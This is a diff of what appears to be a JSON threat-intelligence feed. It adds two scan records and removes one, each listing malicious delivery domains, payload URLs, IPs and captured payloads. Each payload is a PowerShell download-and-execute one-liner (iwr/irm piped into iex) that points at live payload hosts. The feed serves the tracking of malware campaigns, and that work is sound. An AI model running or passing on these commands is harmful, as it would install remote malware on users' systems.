@@ -1,5 +1,62 @@
 [
   {
+    "UrlDomain": "ec2-18-208-215-155.compute-1.amazonaws.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "lovezramexar.info",
+      "cloflare-codes.beer",
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "18.208.215.155"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxmiu7nw04ym0omllu5io9w8",
+    "ScannedAt": "2026-12-14T00:15:25.506000+00:00"
+  },
+  {
+    "UrlDomain": "americanbanditjewelry.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h",
+      "https://americanbanditjewelry.com/"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxmiops204v40omlgtuv7gdm",
+    "ScannedAt": "2026-12-14T00:11:09.097000+00:00"
+  },
+  {
     "UrlDomain": "lauramarrone.ar",
     "DeliveryUrl": [
       "sentrydb.org",
@@ -1581,27 +1638,5 @@
     ],
     "ReportId": "cmxgw6lxv04400omlz0bn4amt",
     "ScannedAt": "2026-12-10T01:42:21.871000+00:00"
-  },
-  {
-    "UrlDomain": "jamibo.nl",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "193.141.3.67"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxgt2fkh00wd0omlel44qw6s",
-    "ScannedAt": "2026-12-10T00:15:08.189000+00:00"
   }
 ]
